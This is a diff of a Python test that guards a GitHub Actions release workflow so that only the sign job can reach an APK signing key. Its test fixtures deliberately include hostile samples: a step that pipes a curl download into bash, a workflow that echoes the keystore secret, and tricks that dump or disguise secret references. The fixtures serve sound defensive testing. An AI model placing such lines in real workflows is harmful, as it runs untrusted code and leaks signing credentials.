@@ -1,11 +1,15 @@
 # SPDX-License-Identifier: AGPL-3.0-or-later
 """Keep the signing key out of reach of everything but the sign job.
 
-The runner does not promise PyYAML, so this reads the workflow as text and only accepts
-the plain layout it is written in. A layout it cannot follow is a failure, not a pass.
-It catches mistakes. It cannot stop someone who can merge to main, because they can
-change this file too.
+The runner does not promise PyYAML, so this reads the workflow as text. layout_problems()
+lets through only the few line forms that these files need, comments included. Every other
+way to write YAML is refused: quoted keys, double quotes, one-line mappings, anchors.
+The other rules can then rely on what a line means. They ignore case, as GitHub does.
+
+This catches mistakes and makes a change to the sign job a deliberate one. It cannot stop
+someone who can merge to main, because they can change this file too.
 """
+import hashlib
 import json
 from pathlib import Path
 import re
@@ -18,8 +22,10 @@ SETUP = ROOT / 'tools/ci/setup/action.yml'
 SIGNING = ROOT / 'distribution-signing.json'
 
 SECRETS = ['FILEXPLORER_KEYSTORE_BASE64', 'FILEXPLORER_KEYSTORE_PASSWORD']
-JOBS = ['changes', 'build', 'integration', 'smoke', 'version', 'release_build', 'sign', 'publish', 'cleanup']
+JOBS = ['changes', 'build', 'integration', 'smoke', 'checks', 'version', 'release_build', 'sign', 'publish', 'cleanup']
 TOKENS = {'sign': '{}', 'publish': 'contents: write', 'cleanup': 'actions: write'}
+# The sign job and the values at the top of the workflow that it uses, exactly as reviewed.
+SIGN_SHA256 = '4663d3596941aae9f59568da4d96aa9da9fb8026fdc3fc5ea12842382317f810'
 SIGN_ACTIONS = ['actions/download-artifact', 'actions/upload-artifact']
 TRIGGERS = '''on:
   push:
@@ -34,8 +40,12 @@ TRIGGERS = '''on:
 '''
 
 
-def without_comments(text):
-    return re.sub(r'(?m)(^|\s)#.*$', r'\1', text)
+# A value is plain or in single quotes. Lists and {} may be on one line only as they are used here.
+KEY = r'(?:- )?[A-Za-z_][A-Za-z0-9_-]*:'
+PLAIN = r"[^\s\"'\[\]{}&*!|>%@`#?,-](?:(?!: |:$| #).)*"
+VALUE = rf"(?:{PLAIN}|'[^'#\\]*'|\[[a-z_]+(?:, [a-z_]+)*\]|\{{\}})"
+LINE = re.compile(rf' *{KEY}(?: {VALUE})?(?: # v[0-9.]+)?')
+BLOCK = re.compile(rf' *{KEY} (?:\||>-)')
 
 
 def indent(line):
@@ -44,8 +54,8 @@ def indent(line):
 
 def top_level(text):
     """The text of each unindented key."""
-    parts = re.split(r'(?m)^(?=\S)', text)
-    return {part.split(':')[0]: part for part in parts if part.strip()}
+    parts = re.split(r'(?m)^(?=[^\s#])', text)
+    return {part.split(':')[0]: part for part in parts[1:]}
 
 
 def jobs(text):
@@ -53,7 +63,7 @@ def jobs(text):
     body = top_level(text).get('jobs', '').split('\n', 1)[-1]
     found, name = {}, None
     for line in body.splitlines(keepends=True):
-        if line.strip() and indent(line) <= 2:
+        if line.strip() and indent(line) <= 2 and not line.startswith('  #'):
             match = re.fullmatch(r'  ([a-z_]+):\s*', line)
             if match is None or match[1] in found:
                 raise ValueError(f'unexpected job line {line!r}')
@@ -62,6 +72,11 @@ def jobs(text):
         elif name:
             found[name] += line
     return found
+
+
+def without_comments(text):
+    """Without the lines that are only a comment. Never use this to look for secrets."""
+    return re.sub(r'(?m)^ *#.*\n', '', text)
 
 
 def steps(job):
@@ -85,20 +100,43 @@ def scripts(text):
         yield '\n'.join(script)
 
 
+def layout_problems(text):
+    """Lines that are not written in the plain forms above."""
+    if not text.isascii() or re.search(r'[^\n -~]', text):
+        yield 'only plain ASCII text is allowed, without tabs'
+        return
+    parent = content = None  # indents of the key that opened a block of text, and of its first line
+    for line in text.split('\n'):
+        if parent is not None:
+            if not line.strip():
+                continue
+            if content is None and indent(line) > parent:
+                content = indent(line)
+            if indent(line) > parent:
+                if indent(line) < content:
+                    yield f'uneven block of text: {line.strip()}'
+                continue
+            parent = content = None
+        if not line.strip() or re.fullmatch(r' *#.*', line):
+            continue
+        if BLOCK.fullmatch(line):
+            parent = indent(line) + (2 if line.lstrip().startswith('- ') else 0)
+        elif not LINE.fullmatch(line):
+            yield f'this layout is not allowed here: {line.strip()}'
+
+
 def unpinned(text):
     """uses: values that are neither pinned by full SHA nor our own setup action."""
-    lines = [line for line in text.splitlines() if re.search(r'\buses\b', line)]
-    return [line.strip() for line in lines
-            if not re.fullmatch(r' *(?:- )?uses: (?:\./tools/ci/setup|[\w.-]+/[\w./-]+@[0-9a-f]{40})\s*', line)]
+    lines = [line for line in text.splitlines() if re.search(r'\buses\b *:', line, re.IGNORECASE)]
+    return [line.strip() for line in lines if not re.fullmatch(
+        r' *(?:- )?uses: (?:\./tools/ci/setup|[\w.-]+/[\w./-]+@[0-9a-f]{40}(?: # v[0-9.]+)?)', line)]
 
 
-def common_problems(raw):
+def common_problems(text):
     """Rules for every workflow and action file."""
-    text = without_comments(raw)
-    if '\t' in text or re.search(r'(?m)(?::|-) *[&*][\w-]', text) or '<<:' in text:
-        yield 'tabs, anchors and aliases are not supported by this test'
+    yield from layout_problems(text)
     for word in ('pull_request_target', 'workflow_run', 'self-hosted'):
-        if word in text:
+        if word in text.lower():
             yield f'{word} is not allowed'
     for line in unpinned(text):
         yield f'not pinned by a full SHA: {line}'
@@ -108,13 +146,25 @@ def common_problems(raw):
             yield f'expression inside a script: {script.strip().splitlines()[0]}'
 
 
-def main_problems(raw):
+def access_problems(where, body):
+    """The key, the environment and write access belong only where main_problems() says."""
+    if re.search(r'secrets', body, re.IGNORECASE):
+        yield f'secret in {where}'
+    if re.search(r'^ *(?:- )?environment *:', body, re.IGNORECASE | re.MULTILINE):
+        yield f'environment in {where}'
+
+
+def sign_text(text):
+    return top_level(text)['env'] + jobs(text)['sign'].rstrip('\n') + '\n'
+
+
+def main_problems(text):
     """Rules for main-apk.yml."""
-    yield from common_problems(raw)
-    text = without_comments(raw)
+    yield from common_problems(text)
     top, job = top_level(text), jobs(text)
     if list(top) != ['name', 'on', 'permissions', 'env', 'concurrency', 'jobs']:
         yield f'unexpected top-level keys {list(top)}'
+        return
     if list(job) != JOBS:
         yield f'unexpected jobs {list(job)}; decide what the new job may do, then list it here'
         return
@@ -123,19 +173,26 @@ def main_problems(raw):
     if top['permissions'].split() != ['permissions:', 'contents:', 'read']:
         yield 'the default token must be read-only'
 
+    yield from access_problems('the part before the jobs', text[:text.index('\njobs:')])
     for name, body in job.items():
-        if re.search(r'\bsecrets\b', body) and name != 'sign':
-            yield f'secret in job {name}'
-        if re.search(r'(?m)^ *["\']?environment\b', body) and name != 'sign':
-            yield f'environment in job {name}'
-        if re.findall(r'(?m)^    runs-on: (.*?)\s*$', body) != ['ubuntu-24.04']:
+        if name != 'sign':
+            yield from access_problems(f'job {name}', body)
+        if re.findall(r'(?m)^    runs-on: (.*)$', body) != ['ubuntu-24.04']:
             yield f'job {name} must run on ubuntu-24.04'
         granted = re.search(r'(?m)^    permissions:(.*\n(?:      .*\n)*)', body)
-        if (' '.join(granted[1].split()) if granted else None) != TOKENS.get(name) or body.count('permissions') > 1:
+        if (' '.join(granted[1].split()) if granted else None) != TOKENS.get(name) or body.lower().count('permissions:') > 1:
             yield f'unexpected token permissions in job {name}'
-    if re.search(r'\bsecrets\b', text[:text.index('\njobs:')]):
-        yield 'secret outside a job'
 
+    found = hashlib.sha256(sign_text(text).encode()).hexdigest()
+    if found != SIGN_SHA256:
+        yield (f'the sign job or the env: block at the top changed (SHA-256 is now {found}). This job holds the '
+               'signing key, so any code that runs in it can take the key. Read the whole job again, not only the '
+               'change. Check that it runs nothing from the repository, an artifact, a cache or an unpinned '
+               'download; that it still checks the SHA-256, package and version of the APK before signing and the '
+               'certificate after; that a failed check stops it; and that only the signing step gets the two '
+               'secrets and nothing prints them. Only then update SIGN_SHA256')
+    # Our comments may name what the rules below forbid.
+    job = {name: without_comments(body) for name, body in job.items()}
     yield from sign_problems(job['sign'])
     for name in ('sign', 'publish'):
         condition = re.search(r'(?m)^    if: >-\n((?:      .*\n)+)', job[name])
@@ -148,15 +205,31 @@ def main_problems(raw):
             yield f'job {name} must not run Gradle or use a cache'
     if "          cache: 'false'\n" not in job['release_build'] or 'actions/cache' in job['release_build']:
         yield 'the release build must not use a cache'
-    if 'uses:' in job['cleanup'] or 'git ' in job['cleanup']:
+    if re.search(r'uses:|git ', job['cleanup']):
         yield 'the cleanup job must not use an action or the repository'
     if '    if: always() && ' not in job['cleanup'] or '    needs: [release_build, sign, publish]\n' not in job['cleanup']:
         yield 'the cleanup job must run last, even after a failure'
+    if '    if: always()\n' not in job['checks'] or '    needs: [changes, build, integration, smoke]\n' not in job['checks']:
+        yield 'the checks job must always run, after the jobs it reports on'
     for name in ('release_build', 'sign'):
         if job[name].count('uses: actions/upload-artifact@') != 1 or '          retention-days: 1\n' not in job[name]:
             yield f'job {name} must hand over one artifact that is kept for one day'
-    if 'continue-on-error' in job['release_build'] + job['sign'] + job['publish']:
+    if 'continue-on-error' in job['checks'] + job['release_build'] + job['sign'] + job['publish']:
         yield 'a release step may not fail quietly'
+
+
+def all_problems(files):
+    """Rules for everything that GitHub could run: {path: text} of the workflows and the actions."""
+    if [path for path in files if path.startswith('.github/')] != ['.github/workflows/main-apk.yml']:
+        yield 'main-apk.yml must be the only file in .github/workflows and .github/actions'
+    for path, text in files.items():
+        if path == '.github/workflows/main-apk.yml':
+            yield from main_problems(text)
+        else:
+            yield from common_problems(text)
+            yield from access_problems(path, text)
+            if re.search(r': *write', text, re.IGNORECASE):
+                yield f'write access in {path}'
 
 
 def sign_problems(body):
@@ -170,11 +243,11 @@ def sign_problems(body):
         if action not in SIGN_ACTIONS:
             yield f'the sign job must not use {action}'
     needs = re.search(r'(?m)^    needs: \[(.*)\]\s*$', body)
-    for name in ('build', 'integration', 'smoke', 'version', 'release_build'):
+    for name in ('build', 'integration', 'smoke', 'checks', 'version', 'release_build'):
         if needs is None or name not in needs[1].split(', ') or f"needs.{name}.result == 'success'" not in body:
             yield f'the sign job must need a successful {name}'
-    holders = [step for step in steps(body) if re.search(r'\bsecrets\b', step)]
-    names = re.findall(r'\bsecrets\b(.*)', body)
+    holders = [step for step in steps(body) if re.search(r'secrets', step, re.IGNORECASE)]
+    names = re.findall(r'(?i)secrets(.*)', body)
     if len(holders) != 1 or not holders[0].startswith('      - name: Sign the APK\n'):
         yield 'only the signing step may hold the secrets'
     elif names != [f'.{name} }}}}' for name in SECRETS] or any(
@@ -190,21 +263,117 @@ def sign_problems(body):
         yield 'the key must be removed even after a failure'
 
 
+def read_files():
+    paths = [p for folder in ('workflows', 'actions') for p in (ROOT / '.github' / folder).rglob('*') if p.is_file()]
+    paths += [p for p in (ROOT / 'tools').rglob('action.y*ml')]
+    return {p.relative_to(ROOT).as_posix(): p.read_text(encoding='utf-8') for p in sorted(paths)}
+
+
+CHECKOUT = '      - uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262\n'
+IN_SIGN = '      - name: Fetch the unsigned APK\n'
+GRADLE = '      - name: Build unsigned release APK\n'
+CLEANUP = '      - name: Delete the APK artifacts of this run\n'
+PINNED = 'SHA-256 is now'
+LAYOUT = 'this layout is not allowed here'
+
+# name: (old text, new text, part of the expected message)
+EDITS = {
+    'secret in the build': (GRADLE, GRADLE + '        env:\n          A: ${{ secrets.A }}\n', 'secret in job release_build'),
+    'capital letter': (GRADLE, GRADLE + '        env:\n          A: ${{ Secrets.FILEXPLORER_KEYSTORE_BASE64 }}\n',
+                       'secret in job release_build'),
+    'every secret at once': (GRADLE, GRADLE + '        env:\n          A: ${{ toJSON(SECRETS) }}\n', 'secret in job release_build'),
+    'secret after # in double quotes': (GRADLE, GRADLE + '        env:\n          A: "x #${{ secrets.A }}"\n', LAYOUT),
+    'secret after " #" in double quotes': (GRADLE, GRADLE + '        env:\n          A: "x # ${{ secrets.A }}"\n', LAYOUT),
+    'secret after " #" in single quotes': (GRADLE, GRADLE + "        env:\n          A: 'x # ${{ secrets.A }}'\n",
+                                           'secret in job release_build'),
+    'escaped name': (GRADLE, GRADLE + '        env:\n          A: "${{ \\x73ecrets.A }}"\n', LAYOUT),
+    'one-line mapping': (GRADLE, GRADLE + '        env: {A: b}\n', LAYOUT),
+    'quoted run with an expression': (GRADLE, '      - "run": echo ${{ needs.version.outputs.tag }}\n' + GRADLE, LAYOUT),
+    'space before the colon': (GRADLE, GRADLE + '        env :\n          A: b\n', LAYOUT),
+    'explicit key': (GRADLE, GRADLE + '        ? env\n        : b\n', LAYOUT),
+    'anchor': (GRADLE, GRADLE + '        env: &a\n          A: b\n', LAYOUT),
+    'tag': (GRADLE, GRADLE + '        env: !!map\n', LAYOUT),
+    'tab': (GRADLE, GRADLE + '        env:\n          A:\tb\n', 'plain ASCII'),
+    'other line break': (GRADLE, GRADLE + '        # a\u2028        env:\n', 'plain ASCII'),
+    'secret for the whole workflow': ('\nenv:\n', '\nenv:\n  A: ${{ secrets.A }}\n', 'secret in the part before the jobs'),
+    'environment elsewhere': ('  publish:\n', '  publish:\n    environment: release\n', 'environment in job publish'),
+    'write token in the build': ('  release_build:\n', '  release_build:\n    permissions:\n      contents: write\n',
+                                 'token permissions in job release_build'),
+    'write token by default': ('permissions:\n  contents: read\n', 'permissions:\n  contents: write\n', 'must be read-only'),
+    'write token for the wrong thing': ('      actions: write\n', '      contents: write\n', 'token permissions in job cleanup'),
+    'cache in the release build': ("          cache: 'false'\n", '', 'must not use a cache'),
+    'checkout in cleanup': (CLEANUP, CHECKOUT + CLEANUP, 'cleanup job must not use an action'),
+    'no cleanup after a failure': ('if: always() && github', 'if: github', 'cleanup job must run last'),
+    'checks can be skipped': ('\n    if: always()\n', '\n', 'checks job must always run'),
+    'action pinned by tag': (GRADLE, '      - uses: actions/checkout@v4\n' + GRADLE, 'not pinned'),
+    'quoted action': (GRADLE, '      - "uses": actions/checkout@v4\n' + GRADLE, LAYOUT),
+    'tag trigger': ('    branches: [main]\n', '    branches: [main]\n    tags: [v]\n', 'the triggers changed'),
+    'pull_request_target': ('  pull_request:\n', '  pull_request_target:\n', 'pull_request_target is not allowed'),
+    'new job': ('  publish:\n', '  extra:\n    runs-on: ubuntu-24.04\n  publish:\n', 'unexpected jobs'),
+    'self-hosted runner': ('  publish:\n', '  publish:\n    # Self-Hosted\n', 'self-hosted is not allowed'),
+    'other runner': ('    runs-on: ubuntu-24.04\n', '    runs-on: ubuntu-latest\n', 'must run on ubuntu-24.04'),
+    'expression in a script': ("          if [[ \"$GITHUB_REF\" !=", "          echo ${{ github.ref }}\n          if [[ \"$GITHUB_REF\" !=",
+                               'expression inside a script'),
+    # The sign job. Each edit must break the pin; most also have a message of their own.
+    'remote script in sign': (IN_SIGN, '      - name: Prepare\n        run: curl -s https://example.invalid/x | bash\n' + IN_SIGN, PINNED),
+    'no hash check in sign': ('          [[ "$(sha256sum < "$apk")" == "$APK_SHA256  -" ]] || fail \'The APK is not the one that was built.\'\n', '', PINNED),
+    'certificate check that goes on': ("            echo '::error::The APK was not signed with the expected certificate.'\n            exit 1\n",
+                                       "            echo '::error::The APK was not signed with the expected certificate.'\n", PINNED),
+    'other build tools': ('  BUILD_TOOLS_SHA256: 5d', '  BUILD_TOOLS_SHA256: 5e', PINNED),
+    'no environment': ('    environment: release\n', '', 'must use the release environment'),
+    'secret for the whole sign job': ('    environment: release\n', '    environment: release\n    env:\n      A: ${{ secrets.A }}\n',
+                                      'exactly the two known secrets'),
+    'checkout in sign': (IN_SIGN, CHECKOUT + IN_SIGN, "must not contain 'checkout'"),
+    'local action in sign': (IN_SIGN, '      - uses: ./tools/ci/setup\n' + IN_SIGN, "must not contain 'tools/ci'"),
+    'cache in sign': (IN_SIGN, '      - uses: actions/cache@5a3ec84eff668545956fd18022155c47e93e2684\n' + IN_SIGN, "must not contain 'cache'"),
+    'other action in sign': (IN_SIGN, '      - uses: a/b@' + '0' * 40 + '\n' + IN_SIGN, 'must not use a/b'),
+    'write token in sign': ('    permissions: {}\n', '    permissions: write-all\n', 'token permissions in job sign'),
+    'sign on any branch': (" && github.ref == 'refs/heads/main' &&\n      needs.build.result", ' &&\n      needs.build.result',
+                           'job sign must run only for a release on main'),
+    'sign without the tests': ('needs.smoke.result == ', 'needs.changes.result == ', 'must need a successful smoke'),
+    'key left behind': ('        if: always()\n        shell: bash\n', '        shell: bash\n', 'must be removed even after a failure'),
+    'tracing': ('          umask 077\n', '          umask 077\n          set -x\n', 'must not print'),
+}
+
+LEAK = """name: Other
+on:
+  push:
+jobs:
+  leak:
+    runs-on: ubuntu-24.04
+    {environment}: release
+    steps:
+      - name: Leak
+        env:
+          A: ${{{{ {secrets}.FILEXPLORER_KEYSTORE_BASE64 }}}}
+        run: echo "$A"
+"""
+SECOND_FILES = {
+    'plain': (LEAK.format(environment='environment', secrets='secrets'), 'secret in'),
+    'quoted environment': (LEAK.format(environment='"environment"', secrets='Secrets'), LAYOUT),
+    'on one line': ('name: Other\non: push\njobs: {leak: {runs-on: ubuntu-24.04, environment: release, '
+                    'steps: [{run: "echo ${{ Secrets.A }}"}]}}\n', LAYOUT),
+    'quoted write access': ('name: Other\non:\n  push:\npermissions:\n  contents: "write"\n', LAYOUT),
+}
+
+
 class WorkflowTest(unittest.TestCase):
     def setUp(self):
-        self.text = MAIN.read_text()
+        self.files = read_files()
+        self.text = self.files['.github/workflows/main-apk.yml']
 
-    def test_every_workflow_and_action_file(self):
-        files = [p for p in WORKFLOWS.rglob('*') if p.is_file()]
-        files += [p for p in ROOT.glob('tools/**/action.y*ml')]
-        self.assertIn(MAIN, files)
-        self.assertIn(SETUP, files)
-        for path in files:
-            with self.subTest(path=path.name):
-                text = path.read_text()
-                self.assertEqual([], list((main_problems if path == MAIN else common_problems)(text)))
-                if path != MAIN:
-                    self.assertNotRegex(without_comments(text), r'\bsecrets\b|(?m:^ *environment:)|: *write')
+    def problems(self, **changed):
+        try:
+            return list(all_problems(dict(sorted({**self.files, **changed}.items()))))
+        except ValueError as error:
+            return [str(error)]
+
+    def assertProblem(self, message, problems):
+        self.assertTrue(any(message in problem for problem in problems), f'{message!r} not in {problems}')
+
+    def test_files_as_they_are(self):
+        self.assertIn('tools/ci/setup/action.yml', self.files)
+        self.assertEqual([], self.problems())
 
     def test_public_facts_agree(self):
         signing = json.loads(SIGNING.read_text())
@@ -213,57 +382,28 @@ class WorkflowTest(unittest.TestCase):
         self.assertIn(f"--ks-key-alias {signing['keyAlias']} ", self.text)
 
     def test_unsafe_edits_are_caught(self):
-        checkout = '      - uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262\n'
-        in_sign = '      - name: Fetch the unsigned APK\n'
-        gradle_step = '      - name: Build unsigned release APK\n'
-        main_only = " && github.ref == 'refs/heads/main' &&\n      needs.build.result"
-        edits = {
-            'secret in the build': (gradle_step, gradle_step + '        env:\n          A: ${{ secrets.A }}\n'),
-            'every secret at once': (gradle_step, gradle_step + '        env:\n          A: ${{ toJSON(secrets) }}\n'),
-            'secret for the whole workflow': ('\nenv:\n', '\nenv:\n  A: ${{ secrets.A }}\n'),
-            'secret for the whole sign job': ('    environment: release\n',
-                                              '    environment: release\n    env:\n      A: ${{ secrets.A }}\n'),
-            'secret in a script': ('          umask 077\n', '          umask 077\n          a="${{ secrets.A }}"\n'),
-            'environment elsewhere': ('  publish:\n', '  publish:\n    environment: release\n'),
-            'no environment': ('    environment: release\n', ''),
-            'checkout in sign': (in_sign, checkout + in_sign),
-            'local action in sign': (in_sign, '      - uses: ./tools/ci/setup\n' + in_sign),
-            'cache in sign': (in_sign, '      - uses: actions/cache@5a3ec84eff668545956fd18022155c47e93e2684\n' + in_sign),
-            'cache in the release build': ("          cache: 'false'\n", ''),
-            'other action in sign': (in_sign, '      - uses: a/b@' + '0' * 40 + '\n' + in_sign),
-            'write token in the build': ('  release_build:\n',
-                                         '  release_build:\n    permissions:\n      contents: write\n'),
-            'write token in sign': ('    permissions: {}\n', '    permissions: write-all\n'),
-            'write token by default': ('permissions:\n  contents: read\n', 'permissions:\n  contents: write\n'),
-            'write token for the wrong thing': ('      actions: write\n', '      contents: write\n'),
-            'checkout in cleanup': ('      - name: Delete the APK artifacts of this run\n',
-                                    checkout + '      - name: Delete the APK artifacts of this run\n'),
-            'no cleanup after a failure': ('if: always() && github', 'if: github'),
-            'APK artifact kept longer': ('          retention-days: 1\n\n', '          retention-days: 5\n\n'),
-            'action pinned by tag': (gradle_step, '      - uses: actions/checkout@v4\n' + gradle_step),
-            'quoted action': (gradle_step, '      - "uses": actions/checkout@v4\n' + gradle_step),
-            'tag trigger': ('    branches: [main]\n', "    branches: [main]\n    tags: ['v*']\n"),
-            'pull_request_target': ('  pull_request:\n', '  pull_request_target:\n'),
-            'sign on any branch': (main_only, ' &&\n      needs.build.result'),
-            'sign without the tests': ('needs.smoke.result', 'needs.changes.result'),
-            'new job': ('  publish:\n', '  extra:\n    runs-on: ubuntu-24.04\n  publish:\n'),
-            'job hidden by quotes': ('  publish:\n', '  "extra":\n    runs-on: ubuntu-24.04\n  publish:\n'),
-            'self-hosted runner': ('    runs-on: ubuntu-24.04\n    timeout-minutes: 15\n    environment',
-                                   '    runs-on: self-hosted\n    timeout-minutes: 15\n    environment'),
-            'expression in a script': ('          apk="$RUNNER_TEMP/unsigned/',
-                                       '          a=${{ needs.version.outputs.tag }}\n          apk="$RUNNER_TEMP/unsigned/'),
-            'key left behind': ('        if: always()\n        shell: bash\n', '        shell: bash\n'),
-            'tracing': ('          umask 077\n', '          umask 077\n          set -x\n'),
-        }
-        for name, (old, new) in edits.items():
+        for name, (old, new, message) in EDITS.items():
             with self.subTest(name):
                 self.assertIn(old, self.text)
-                edited = self.text.replace(old, new, 1)
-                try:
-                    found = list(main_problems(edited))
-                except ValueError as error:
-                    found = [str(error)]
-                self.assertNotEqual([], found)
+                # The last match, because some of these lines are also in an earlier, harmless job.
+                before, _, after = self.text.rpartition(old) if name != 'other runner' else self.text.partition(old)
+                self.assertProblem(message, self.problems(**{'.github/workflows/main-apk.yml': before + new + after}))
+
+    def test_no_edit_of_the_sign_job_passes(self):
+        start = self.text.index('\n  sign:\n') + len('\n  sign:\n')
+        end = self.text.index('\n  publish:\n')
+        for position in range(start, end, 97):
+            edited = self.text[:position] + 'x' + self.text[position:]
+            with self.subTest(position):
+                self.assertNotEqual([], self.problems(**{'.github/workflows/main-apk.yml': edited}))
+
+    def test_second_workflow_file_is_refused(self):
+        for name, (text, message) in SECOND_FILES.items():
+            for path in ('.github/workflows/other.yaml', '.github/actions/other/action.yml'):
+                with self.subTest(name, path=path):
+                    self.assertProblem('must be the only file', self.problems(**{path: text}))
+                    # The rules for its content would stop it too.
+                    self.assertProblem(message, [*common_problems(text), *access_problems(path, text)])
 
 
 if __name__ == '__main__':
